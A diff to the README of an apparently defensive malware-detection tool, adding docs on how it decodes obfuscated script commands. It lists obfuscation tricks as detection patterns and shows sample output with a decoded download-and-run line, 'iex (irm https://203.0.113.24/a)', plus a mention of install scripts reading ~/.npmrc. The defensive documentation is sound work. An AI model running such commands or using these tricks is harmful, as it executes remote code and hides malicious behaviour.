@@ -100,7 +100,8 @@ from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows,
   scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
   program that hides its command, loads something from the internet at each start, or starts from a
   folder for temporary files or from your downloads. It also shows one like Node.js or Python that runs a
-  script from there. On Windows, it also shows one that nobody signed in a folder of the user.
+  script from there. On Windows, it also shows one that nobody signed in a folder of the user. If a command
+  [hides something](#scripts-that-hide-something), it also shows what that is.
 - **Other places on Windows where malware starts.** Many good programs use them too, so an entry alone gives
   no warning:
 
@@ -116,7 +117,7 @@ from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows,
   Windows needs the entries of Winlogon, or nobody can log in any more. So Oopsdex never says to delete them, only
   what Windows itself has there. What needs an administrator is in a list at the end of the result.
 - **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
-  is fine, but reading `~/.npmrc` isn't.
+  is fine, but reading `~/.npmrc` isn't, also if the command hides it.
 - **Python:** what Python runs at each start, in each environment in this folder. An environment is a folder
   with `pyvenv.cfg`, like `.venv`. It reads the lines of `.pth` files that begin with `import`, the modules that
   the `.start` files of Python 3.15 name, and `sitecustomize.py` and `usercustomize.py`. The `RECORD` of each
@@ -210,6 +211,9 @@ After that, it says what to do, with the commands for it.
   same. Other letters alone are fine, like in a Kurdish, Arabic, Russian or Chinese name. The copies of Windows
   in `WinSxS` count as real, but not the ones in an old Windows folder like `C:\Windows.old`, because anybody
   can make a folder with that name.
+- **What a script hides:** malware often writes its commands so that nobody can read them, like `'ie' + 'x'` or
+  a long text in Base64. Oopsdex makes that readable without running it, and shows it. See
+  [Scripts that hide something](#scripts-that-hide-something).
 - **Macros in documents of Office:** a macro is a small program in a Word, Excel or PowerPoint file. Many companies
   have such documents, so a macro alone is no warning. It is one if the macro runs by itself and also starts a
   program, loads something from the internet or hides what it uses, also in another macro that it calls. It only reads the text of the macros, and never
@@ -244,6 +248,48 @@ result, and the exit code is 2.
 
 Oopsdex itself sends nothing. Your antivirus program works as you set it up: Microsoft Defender can ask
 Microsoft about a file, and macOS can ask Apple.
+
+### Scripts that hide something
+
+A script can hide what it does. Oopsdex reads these tricks in scripts, in macros, in shortcuts, in install scripts, in what
+Python runs at each start, and in the commands of programs that start by themselves:
+
+| Trick | For example | Where |
+| --- | --- | --- |
+| The command of PowerShell in Base64 | `powershell -EncodedCommand aQBlAHgA...`, `-enc`, `-e` | Every script |
+| A text in Base64 or as hexadecimal numbers, also packed with gzip, deflate or bzip2 | `atob("Y3VybA==")`, `base64 -d` | Every script |
+| A text in pieces | `'ie' + 'x'`, `-join`, `"{1}{0}" -f 'x','ie'`, `${a}${b}`, `['cu', 'rl'].join('')` | PowerShell, JavaScript, Python, shell, Windows batch |
+| Signs in a word that do nothing | `` i`ex ``, `c^url`, `c''url`, `c\url` | PowerShell, Windows batch, shell |
+| Numbers of letters | `[char]105`, `String.fromCharCode(105)`, `chr(105)`, `\x69`, `\u0069`, `%69` | PowerShell, JavaScript, Python, shell |
+| Turned around, replaced or calculated with a key | `'xei'[::-1]`, `.replace('zz', '')`, `-bxor 35` | PowerShell, JavaScript, Python |
+| A part of a variable | `%a:~3,1%`, `$env:ComSpec[4,26,25]` | Windows batch, PowerShell |
+
+They can also be in each other, like gzip in Base64 in `-EncodedCommand`. The warning shows the readable line, and says
+where and how it was hidden:
+
+```console
+$ oopsdex guard --file setup.ps1
+...
+● It loads a program from the internet at each start
+  iex (irm https://203.0.113.24/a)
+
+  Why:   This was hidden in line 1, in Base64. Good programs rarely hide what they do.
+```
+
+Oopsdex never runs any part of a script, and writes nothing that was hidden into a file. Hiding alone is no
+warning: pictures, fonts and certificates are in Base64 too. Only a sign in the readable text counts.
+
+It can't read everything:
+
+- **What comes from somewhere else**, like the internet, another file or the computer itself. If a script runs
+  something like that after it decodes it, Oopsdex says which line it is.
+- **What is encrypted**, like with AES, and what a loop calculates step by step. It only knows a key for each letter in
+  one line, like `-bxor 35`.
+- **Long functions of the script itself** that decode something. It calculates only short ones without a loop.
+- **Other languages**, like PHP, Perl, Ruby or VBScript, and macros: there, it only finds Base64, hexadecimal numbers and
+  commands of PowerShell.
+- **What is too big:** it stops after 12 texts in each other, 8 MB for one text, or 32 MB for all of them. Then it
+  says that it didn't read a part. A very small file can become many gigabytes.
 
 ### Scan your computer or a folder
 
